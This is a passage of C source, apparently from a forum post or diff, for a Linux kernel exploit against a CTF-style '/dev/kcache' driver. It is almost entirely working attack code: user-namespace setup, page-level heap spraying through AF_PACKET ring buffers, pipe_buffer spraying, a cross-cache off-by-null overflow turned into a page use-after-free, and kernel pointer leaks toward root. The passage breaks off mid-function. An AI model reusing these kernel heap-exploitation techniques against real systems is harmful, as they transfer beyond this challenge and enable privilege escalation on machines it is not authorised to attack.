+size_t user_cs, user_ss, user_rflags, user_sp;
+void save_status()
+{
+&nbsp; &nbsp; __asm__("mov user_cs, cs;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"mov user_ss, ss;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"mov user_sp, rsp;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"pushf;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"pop user_rflags;"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;);
+&nbsp; &nbsp; printf("\033[34m\033[1m<li> Status has been saved.\033[0m\n");
+}
+
+/* bind the process to specific core */
+void bind_core(int core)
+{
+&nbsp; &nbsp; cpu_set_t cpu_set;
+
+&nbsp; &nbsp; CPU_ZERO(&cpu_set);
+&nbsp; &nbsp; CPU_SET(core, &cpu_set);
+&nbsp; &nbsp; sched_setaffinity(getpid(), sizeof(cpu_set), &cpu_set);
+
+&nbsp; &nbsp; printf("\033[34m\033[1m<li> Process binded to core \033[0m%d\n", core);
+}
+
+/**
+ * <a href="https://www.52pojie.cn/home.php?mod=space&uid=190858" target="_blank">@brief</a> create an isolate namespace
+ * note that the caller **SHOULD NOT** be used to get the root, but an operator
+ * to perform basic exploiting operations in it only
+ */
+void unshare_setup(void)
+{
+&nbsp; &nbsp; char edit[0x100];
+&nbsp; &nbsp; int tmp_fd;
+
+&nbsp; &nbsp; unshare(CLONE_NEWNS | CLONE_NEWUSER | CLONE_NEWNET);
+
+&nbsp; &nbsp; tmp_fd = open("/proc/self/setgroups", O_WRONLY);
+&nbsp; &nbsp; write(tmp_fd, "deny", strlen("deny"));
+&nbsp; &nbsp; close(tmp_fd);
+
+&nbsp; &nbsp; tmp_fd = open("/proc/self/uid_map", O_WRONLY);
+&nbsp; &nbsp; snprintf(edit, sizeof(edit), "0 %d 1", getuid());
+&nbsp; &nbsp; write(tmp_fd, edit, strlen(edit));
+&nbsp; &nbsp; close(tmp_fd);
+
+&nbsp; &nbsp; tmp_fd = open("/proc/self/gid_map", O_WRONLY);
+&nbsp; &nbsp; snprintf(edit, sizeof(edit), "0 %d 1", getgid());
+&nbsp; &nbsp; write(tmp_fd, edit, strlen(edit));
+&nbsp; &nbsp; close(tmp_fd);
+}
+
+struct page;
+struct pipe_inode_info;
+struct pipe_buf_operations;
+
+/* read start from len to offset, write start from offset */
+struct pipe_buffer {
+&nbsp; &nbsp; struct page *page;
+&nbsp; &nbsp; unsigned int offset, len;
+&nbsp; &nbsp; const struct pipe_buf_operations *ops;
+&nbsp; &nbsp; unsigned int flags;
+&nbsp; &nbsp; unsigned long private;
+};
+
+struct pipe_buf_operations {
+&nbsp; &nbsp; /*
+&nbsp; &nbsp;&nbsp;&nbsp;* -&gt;confirm() verifies that the data in the pipe buffer is there
+&nbsp; &nbsp;&nbsp;&nbsp;* and that the contents are good. If the pages in the pipe belong
+&nbsp; &nbsp;&nbsp;&nbsp;* to a file system, we may need to wait for IO completion in this
+&nbsp; &nbsp;&nbsp;&nbsp;* hook. Returns 0 for good, or a negative error value in case of
+&nbsp; &nbsp;&nbsp;&nbsp;* error.&nbsp;&nbsp;If not present all pages are considered good.
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; int (*confirm)(struct pipe_inode_info *, struct pipe_buffer *);
+
+&nbsp; &nbsp; /*
+&nbsp; &nbsp;&nbsp;&nbsp;* When the contents of this pipe buffer has been completely
+&nbsp; &nbsp;&nbsp;&nbsp;* consumed by a reader, -&gt;release() is called.
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; void (*release)(struct pipe_inode_info *, struct pipe_buffer *);
+
+&nbsp; &nbsp; /*
+&nbsp; &nbsp;&nbsp;&nbsp;* Attempt to take ownership of the pipe buffer and its contents.
+&nbsp; &nbsp;&nbsp;&nbsp;* -&gt;try_steal() returns %true for success, in which case the contents
+&nbsp; &nbsp;&nbsp;&nbsp;* of the pipe (the buf-&gt;page) is locked and now completely owned by the
+&nbsp; &nbsp;&nbsp;&nbsp;* caller. The page may then be transferred to a different mapping, the
+&nbsp; &nbsp;&nbsp;&nbsp;* most often used case is insertion into different file address space
+&nbsp; &nbsp;&nbsp;&nbsp;* cache.
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; int (*try_steal)(struct pipe_inode_info *, struct pipe_buffer *);
+
+&nbsp; &nbsp; /*
+&nbsp; &nbsp;&nbsp;&nbsp;* Get a reference to the pipe buffer.
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; int (*get)(struct pipe_inode_info *, struct pipe_buffer *);
+};
+
+/**
+ * II - interface to interact with /dev/kcache
+ */
+#define KCACHE_SIZE 2048
+#define KCACHE_NUM 0x10
+
+#define KCACHE_ALLOC 0x114
+#define KCACHE_APPEND 0x514
+#define KCACHE_READ 0x1919
+#define KCACHE_FREE 0x810
+
+struct kcache_cmd {
+&nbsp; &nbsp; int idx;
+&nbsp; &nbsp; unsigned int sz;
+&nbsp; &nbsp; void *buf;
+};
+
+int dev_fd;
+
+int kcache_alloc(int index, unsigned int size, char *buf)
+{
+&nbsp; &nbsp; struct kcache_cmd cmd = {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.idx = index,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.sz = size,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.buf = buf,
+&nbsp; &nbsp; };
+
+&nbsp; &nbsp; return ioctl(dev_fd, KCACHE_ALLOC, &cmd);
+}
+
+int kcache_append(int index, unsigned int size, char *buf)
+{
+&nbsp; &nbsp; struct kcache_cmd cmd = {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.idx = index,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.sz = size,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.buf = buf,
+&nbsp; &nbsp; };
+
+&nbsp; &nbsp; return ioctl(dev_fd, KCACHE_APPEND, &cmd);
+}
+
+int kcache_read(int index, unsigned int size, char *buf)
+{
+&nbsp; &nbsp; struct kcache_cmd cmd = {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.idx = index,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.sz = size,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.buf = buf,
+&nbsp; &nbsp; };
+
+&nbsp; &nbsp; return ioctl(dev_fd, KCACHE_READ, &cmd);
+}
+
+int kcache_free(int index)
+{
+&nbsp; &nbsp; struct kcache_cmd cmd = {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.idx = index,
+&nbsp; &nbsp; };
+
+&nbsp; &nbsp; return ioctl(dev_fd, KCACHE_FREE, &cmd);
+}
+
+/**
+ * III -&nbsp;&nbsp;pgv pages sprayer related 
+ * not that we should create two process:
+ * - the parent is the one to send cmd and get root
+ * - the child creates an isolate userspace by calling unshare_setup(),
+ *&nbsp; &nbsp;&nbsp; &nbsp;receiving cmd from parent and operates it only
+ */
+#define PGV_PAGE_NUM 1000
+#define PACKET_VERSION 10
+#define PACKET_TX_RING 13
+
+struct tpacket_req {
+&nbsp; &nbsp; unsigned int tp_block_size;
+&nbsp; &nbsp; unsigned int tp_block_nr;
+&nbsp; &nbsp; unsigned int tp_frame_size;
+&nbsp; &nbsp; unsigned int tp_frame_nr;
+};
+
+/* each allocation is (size * nr) bytes, aligned to PAGE_SIZE */
+struct pgv_page_request {
+&nbsp; &nbsp; int idx;
+&nbsp; &nbsp; int cmd;
+&nbsp; &nbsp; unsigned int size;
+&nbsp; &nbsp; unsigned int nr;
+};
+
+/* operations type */
+enum {
+&nbsp; &nbsp; CMD_ALLOC_PAGE,
+&nbsp; &nbsp; CMD_FREE_PAGE,
+&nbsp; &nbsp; CMD_EXIT,
+};
+
+/* tpacket version for setsockopt */
+enum tpacket_versions {
+&nbsp; &nbsp; TPACKET_V1,
+&nbsp; &nbsp; TPACKET_V2,
+&nbsp; &nbsp; TPACKET_V3,
+};
+
+/* pipe for cmd communication */
+int cmd_pipe_req[2], cmd_pipe_reply[2];
+
+/* create a socket and alloc pages, return the socket fd */
+int create_socket_and_alloc_pages(unsigned int size, unsigned int nr)
+{
+&nbsp; &nbsp; struct tpacket_req req;
+&nbsp; &nbsp; int socket_fd, version;
+&nbsp; &nbsp; int ret;
+
+&nbsp; &nbsp; socket_fd = socket(AF_PACKET, SOCK_RAW, PF_PACKET);
+&nbsp; &nbsp; if (socket_fd &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("[x] failed at socket(AF_PACKET, SOCK_RAW, PF_PACKET)\n");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ret = socket_fd;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;goto err_out;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; version = TPACKET_V1;
+&nbsp; &nbsp; ret = setsockopt(socket_fd, SOL_PACKET, PACKET_VERSION, 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&version, sizeof(version));
+&nbsp; &nbsp; if (ret &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("[x] failed at setsockopt(PACKET_VERSION)\n");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;goto err_setsockopt;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; memset(&req, 0, sizeof(req));
+&nbsp; &nbsp; req.tp_block_size = size;
+&nbsp; &nbsp; req.tp_block_nr = nr;
+&nbsp; &nbsp; req.tp_frame_size = 0x1000;
+&nbsp; &nbsp; req.tp_frame_nr = (req.tp_block_size * req.tp_block_nr) / req.tp_frame_size;
+
+&nbsp; &nbsp; ret = setsockopt(socket_fd, SOL_PACKET, PACKET_TX_RING, &req, sizeof(req));
+&nbsp; &nbsp; if (ret &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("[x] failed at setsockopt(PACKET_TX_RING)\n");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;goto err_setsockopt;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; return socket_fd;
+
+err_setsockopt:
+&nbsp; &nbsp; close(socket_fd);
+err_out:
+&nbsp; &nbsp; return ret;
+}
+
+/* the parent process should call it to send command of allocation to child */
+int alloc_page(int idx, unsigned int size, unsigned int nr)
+{
+&nbsp; &nbsp; struct pgv_page_request req = {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.idx = idx,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.cmd = CMD_ALLOC_PAGE,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.size = size,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.nr = nr,
+&nbsp; &nbsp; };
+&nbsp; &nbsp; int ret;
+
+&nbsp; &nbsp; write(cmd_pipe_req[1], &req, sizeof(struct pgv_page_request));
+&nbsp; &nbsp; read(cmd_pipe_reply[0], &ret, sizeof(ret));
+
+&nbsp; &nbsp; return ret;
+}
+
+/* the parent process should call it to send command of freeing to child */
+int free_page(int idx)
+{
+&nbsp; &nbsp; struct pgv_page_request req = {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.idx = idx,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;.cmd = CMD_FREE_PAGE,
+&nbsp; &nbsp; };
+&nbsp; &nbsp; int ret;
+
+&nbsp; &nbsp; write(cmd_pipe_req[1], &req, sizeof(req));
+&nbsp; &nbsp; read(cmd_pipe_reply[0], &ret, sizeof(ret));
+
+&nbsp; &nbsp; usleep(10000);
+
+&nbsp; &nbsp; return ret;
+}
+
+/* the child, handler for commands from the pipe */
+void spray_cmd_handler(void)
+{
+&nbsp; &nbsp; struct pgv_page_request req;
+&nbsp; &nbsp; int socket_fd[PGV_PAGE_NUM];
+&nbsp; &nbsp; int ret;
+
+&nbsp; &nbsp; /* create an isolate namespace*/
+&nbsp; &nbsp; unshare_setup();
+
+&nbsp; &nbsp; /* handler request */
+&nbsp; &nbsp; do {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;read(cmd_pipe_req[0], &req, sizeof(req));
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (req.cmd == CMD_ALLOC_PAGE) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ret = create_socket_and_alloc_pages(req.size, req.nr);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;socket_fd[req.idx] = ret;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;} else if (req.cmd == CMD_FREE_PAGE) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ret = close(socket_fd[req.idx]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;} else {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[x] invalid request: %d\n", req.cmd);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;write(cmd_pipe_reply[1], &ret, sizeof(ret));
+&nbsp; &nbsp; } while (req.cmd != CMD_EXIT);
+}
+
+/* init pgv-exploit subsystem :) */
+void prepare_pgv_system(void)
+{
+&nbsp; &nbsp; /* pipe for pgv */
+&nbsp; &nbsp; pipe(cmd_pipe_req);
+&nbsp; &nbsp; pipe(cmd_pipe_reply);
+
+&nbsp; &nbsp; /* child process for pages spray */
+&nbsp; &nbsp; if (!fork()) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;spray_cmd_handler();
+&nbsp; &nbsp; }
+}
+
+/**
+ * IV - config for page-level heap spray and heap fengshui
+ */
+#define PIPE_SPRAY_NUM 200
+
+#define PGV_1PAGE_SPRAY_NUM 0x20
+
+#define PGV_4PAGES_START_IDX PGV_1PAGE_SPRAY_NUM
+#define PGV_4PAGES_SPRAY_NUM 0x40
+
+#define PGV_8PAGES_START_IDX (PGV_4PAGES_START_IDX + PGV_4PAGES_SPRAY_NUM)
+#define PGV_8PAGES_SPRAY_NUM 0x40
+
+int pgv_1page_start_idx = 0;
+int pgv_4pages_start_idx = PGV_4PAGES_START_IDX;
+int pgv_8pages_start_idx = PGV_8PAGES_START_IDX;
+
+/* spray pages in different size for various usages */
+void prepare_pgv_pages(void)
+{
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* We want a more clear and continuous memory there, which require us to 
+&nbsp; &nbsp;&nbsp;&nbsp;* make the noise less in allocating order-3 pages.
+&nbsp; &nbsp;&nbsp;&nbsp;* So we pre-allocate the pages for those noisy objects there.
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; puts("<li> spray pgv order-0 pages...");
+&nbsp; &nbsp; for (int i = 0; i &lt; PGV_1PAGE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (alloc_page(i, 0x1000, 1) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[x] failed to create %d socket for pages spraying!\n", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; puts("<li> spray pgv order-2 pages...");
+&nbsp; &nbsp; for (int i = 0; i &lt; PGV_4PAGES_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (alloc_page(PGV_4PAGES_START_IDX + i, 0x1000 * 4, 1) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[x] failed to create %d socket for pages spraying!\n", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* spray 8 pages for page-level heap fengshui */
+&nbsp; &nbsp; puts("<li> spray pgv order-3 pages...");
+&nbsp; &nbsp; for (int i = 0; i &lt; PGV_8PAGES_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* a socket need 1 obj: sock_inode_cache, 19 objs for 1 slub on 4 page*/
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i % 19 == 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;free_page(pgv_4pages_start_idx++);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* a socket need 1 dentry: dentry, 21 objs for 1 slub on 1 page */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i % 21 == 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;free_page(pgv_1page_start_idx += 2);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* a pgv need 1 obj: kmalloc-8, 512 objs for 1 slub on 1 page*/
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i % 512 == 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;free_page(pgv_1page_start_idx += 2);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (alloc_page(PGV_8PAGES_START_IDX + i, 0x1000 * 8, 1) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[x] failed to create %d socket for pages spraying!\n", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; puts("");
+}
+
+/* for pipe escalation */
+#define SND_PIPE_BUF_SZ 96
+#define TRD_PIPE_BUF_SZ 192
+
+int pipe_fd[PIPE_SPRAY_NUM][2];
+int orig_pid = -1, victim_pid = -1;
+int snd_orig_pid = -1, snd_vicitm_pid = -1;
+int self_2nd_pipe_pid = -1, self_3rd_pipe_pid = -1, self_4th_pipe_pid = -1;
+
+struct pipe_buffer info_pipe_buf;
+
+int extend_pipe_buffer_to_4k(int start_idx, int nr)
+{
+&nbsp; &nbsp; for (int i = 0; i &lt; nr; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* let the pipe_buffer to be allocated on order-3 pages (kmalloc-4k) */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i % 8 == 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;free_page(pgv_8pages_start_idx++);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* a pipe_buffer on 1k is for 16 pages, so 4k for 64 pages */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (fcntl(pipe_fd[start_idx + i][1], F_SETPIPE_SZ, 0x1000 * 64) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[x] failed to extend %d pipe!\n", start_idx + i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return -1;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; return 0;
+}
+
+/**
+ *&nbsp;&nbsp;V - FIRST exploit stage - cross-cache overflow to make page-level UAF
+*/
+
+void corrupting_first_level_pipe_for_page_uaf(void)
+{
+&nbsp; &nbsp; char buf[0x1000];
+
+&nbsp; &nbsp; puts("<li> spray pipe_buffer...");
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i ++) {
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (pipe(pipe_fd[i]) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[x] failed to alloc %d pipe!", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;err_exit("FAILED to create pipe!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* spray pipe_buffer on order-2 pages, make vul-obj slub around with that.*/
+
+&nbsp; &nbsp; puts("<li> exetend pipe_buffer...");
+&nbsp; &nbsp; if (extend_pipe_buffer_to_4k(0, PIPE_SPRAY_NUM / 2) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to extend pipe!");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; puts("<li> spray vulnerable 2k obj...");
+&nbsp; &nbsp; free_page(pgv_8pages_start_idx++);
+&nbsp; &nbsp; for (int i = 0; i &lt; KCACHE_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;kcache_alloc(i, 8, "arttnba3");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; puts("<li> exetend pipe_buffer...");
+&nbsp; &nbsp; if (extend_pipe_buffer_to_4k(PIPE_SPRAY_NUM / 2, PIPE_SPRAY_NUM / 2) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to extend pipe!");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; puts("<li> allocating pipe pages...");
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;write(pipe_fd[i][1], "arttnba3", 8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;write(pipe_fd[i][1], &i, sizeof(int));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;write(pipe_fd[i][1], &i, sizeof(int));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;write(pipe_fd[i][1], &i, sizeof(int));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;write(pipe_fd[i][1], "arttnba3", 8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;write(pipe_fd[i][1], "arttnba3", 8);&nbsp;&nbsp;/* prevent pipe_release() */
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* try to trigger cross-cache overflow */
+&nbsp; &nbsp; puts("<li> trigerring cross-cache off-by-null...");
+&nbsp; &nbsp; for (int i = 0; i &lt; KCACHE_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;kcache_append(i, KCACHE_SIZE - 8, buf);
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* checking for cross-cache overflow */
+&nbsp; &nbsp; puts("<li> checking for corruption...");
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;char a3_str[0x10];
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;int nr;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;memset(a3_str, '\0', sizeof(a3_str));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;read(pipe_fd[i][0], a3_str, 8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;read(pipe_fd[i][0], &nr, sizeof(int));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!strcmp(a3_str, "arttnba3") && nr != i) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;orig_pid = nr;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;victim_pid = i;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[32m\033[1m[+] Found victim: \033[0m%d "
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "\033[32m\033[1m, orig: \033[0m%d\n\n", 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; victim_pid, orig_pid);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (victim_pid == -1) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to corrupt pipe_buffer!");
+&nbsp; &nbsp; }
+}
+
+void corrupting_second_level_pipe_for_pipe_uaf(void)
+{
+&nbsp; &nbsp; size_t buf[0x1000];
+&nbsp; &nbsp; size_t snd_pipe_sz = 0x1000 * (SND_PIPE_BUF_SZ/sizeof(struct pipe_buffer));
+
+&nbsp; &nbsp; memset(buf, '\0', sizeof(buf));
+
+&nbsp; &nbsp; /* let the page's ptr at pipe_buffer */
+&nbsp; &nbsp; write(pipe_fd[victim_pid][1], buf, SND_PIPE_BUF_SZ*2 - 24 - 3*sizeof(int));
+
+&nbsp; &nbsp; /* free orignal pipe's page */
+&nbsp; &nbsp; puts("<li> free original pipe...");
+&nbsp; &nbsp; close(pipe_fd[orig_pid][0]);
+&nbsp; &nbsp; close(pipe_fd[orig_pid][1]);
+
+&nbsp; &nbsp; /* try to rehit victim page by reallocating pipe_buffer */
+&nbsp; &nbsp; puts("<li> fcntl() to set the pipe_buffer on victim page...");
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i == orig_pid || i == victim_pid) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (fcntl(pipe_fd[i][1], F_SETPIPE_SZ, snd_pipe_sz) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[x] failed to resize %d pipe!\n", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;err_exit("FAILED to re-alloc pipe_buffer!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* read victim page to check whether we've successfully hit it */
+&nbsp; &nbsp; read(pipe_fd[victim_pid][0], buf, SND_PIPE_BUF_SZ - 8 - sizeof(int));
+&nbsp; &nbsp; read(pipe_fd[victim_pid][0], &info_pipe_buf, sizeof(info_pipe_buf));
+
+&nbsp; &nbsp; printf("\033[34m\033[1m[?] info_pipe_buf-&gt;page: \033[0m%p\n" 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"\033[34m\033[1m[?] info_pipe_buf-&gt;ops: \033[0m%p\n", 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;info_pipe_buf.page, info_pipe_buf.ops);
+
+&nbsp; &nbsp; if ((size_t) info_pipe_buf.page &lt; 0xffff000000000000
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;|| (size_t) info_pipe_buf.ops &lt; 0xffffffff81000000) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to re-hit victim page!");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; puts("\033[32m\033[1m[+] Successfully to hit the UAF page!\033[0m");
+&nbsp; &nbsp; printf("\033[32m\033[1m[+] Got page leak:\033[0m %p\n", info_pipe_buf.page);
+&nbsp; &nbsp; puts("");
+
+&nbsp; &nbsp; /* construct a second-level page uaf */
+&nbsp; &nbsp; puts("<li> construct a second-level uaf pipe page...");
+&nbsp; &nbsp; info_pipe_buf.page = (struct page*) ((size_t) info_pipe_buf.page + 0x40);
+&nbsp; &nbsp; write(pipe_fd[victim_pid][1], &info_pipe_buf, sizeof(info_pipe_buf));
+
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;int nr;
+
